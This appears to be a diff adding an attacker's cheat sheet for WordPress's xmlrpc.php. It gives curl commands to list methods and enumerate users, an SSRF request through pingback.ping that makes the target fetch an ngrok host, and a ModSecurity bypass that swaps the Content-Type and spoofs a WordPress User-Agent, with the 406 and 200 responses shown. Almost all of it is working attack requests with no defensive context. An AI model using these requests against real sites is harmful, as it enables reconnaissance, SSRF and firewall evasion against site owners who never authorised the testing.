@@ -1,0 +1,72 @@
+Commands for:
+
+
+listing xmlrpc Methods:
+
+curl -s -X POST https://target.com/xmlrpc.php \
+  -d '<?xml 
+version="1.0"?><methodCall><methodName>system.listMethods</methodName></methodCall>
+
+
+User Enumeration:
+curl -s -X POST https://target.com/xmlrpc.php \
+    -H "Content-Type: text/xml" \
+    -d '<?xml version="1.0"?><methodCall><methodName>wp.getAuthors</methodName><params><param><va
+  lue><int>1</int></value></param><param><value><string>x</string></value></param><param><value><
+  string>x</string></value></param></params></methodCall>'
+
+
+SSRF:
+
+Abuses the pingback.ping method on xmlrpc.php
+Originaly used for linking blogs
+
+ pingback.ping(sourceURI, targetURI)
+ #sourceURI — the destination the server fetches (Ngrok)
+ #targetURI -> the gate on the target site (real post)
+ 
+
+  Common Problem:
+
+  The script sends Content-Type: text/xml, which ModSecurity (the WAF on that server) blocked with a 406 Not Acceptable
+
+  POST /xmlrpc.php HTTP/2
+  Host: example.com.br
+  Content-Type: text/xml
+  User-Agent: Mozilla/5.0
+
+  <?xml version="1.0" encoding="UTF-8"?>
+  <methodCall>
+    <methodName>pingback.ping</methodName>
+    <params>
+      <param><value><string>https://nonimpulsively-nonembryonal-caryn.ngrok-free.dev</string></value></param>
+      <param><value><string>https://example.com.br/?p=1</string></value></param>
+    </params>
+  </methodCall>
+
+  Response:
+  HTTP/2 406 Not Acceptable
+
+
+FIX
+
+Switched to Content-Type: application/xml and changed the User-Agent to mimic WordPress itself
+
+WAF was bypassed
+ POST /xmlrpc.php HTTP/2
+  Host: example.com.br
+  Content-Type: application/xml
+  User-Agent: WordPress/6.5; https://example.com.br
+
+  <?xml version="1.0" encoding="UTF-8"?>
+  <methodCall>
+    <methodName>pingback.ping</methodName>
+    <params>
+      <param><value><string>https://nonimpulsively-nonembryonal-caryn.ngrok-free.dev</string></value></param>
+      <param><value><string>https://examples.com.br/?p=1</string></value></param>
+    </params>
+  </methodCall>
+
+  Response:
+  HTTP/2 200 OK
+  Content-Type: text/xml; charset=UTF-8
